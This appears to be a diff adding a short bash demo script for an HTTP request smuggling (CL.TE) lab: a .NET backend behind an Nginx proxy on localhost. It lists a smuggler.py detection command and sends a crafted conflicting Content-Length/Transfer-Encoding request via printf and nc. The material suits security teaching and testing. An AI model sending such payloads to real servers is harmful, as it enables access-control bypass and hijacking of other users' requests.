@@ -1,0 +1,17 @@
+#!/usr/bin/env bash
+echo "=== HTTP Request Smuggling (CL.TE) Demo ==="
+echo ""
+echo "--- Setup ---"
+echo "Terminal 1: dotnet run"
+echo "Terminal 2: docker compose up"
+echo ""
+echo "--- Detection ---"
+echo "python3 smuggler.py -u http://localhost:8080/ -m CL.TE"
+echo ""
+echo "--- Manual CL.TE smuggling ---"
+printf 'POST / HTTP/1.1\r\nHost: localhost\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nSMUGGLED' | nc localhost 8080
+echo ""
+echo "Check backend (dotnet) logs for the smuggled request."
+echo ""
+echo "Note: ASP.NET Core Kestrel rejects ambiguous bodies by default since .NET 6."
+echo "This demo shows the vulnerability at the reverse proxy layer (Nginx)."
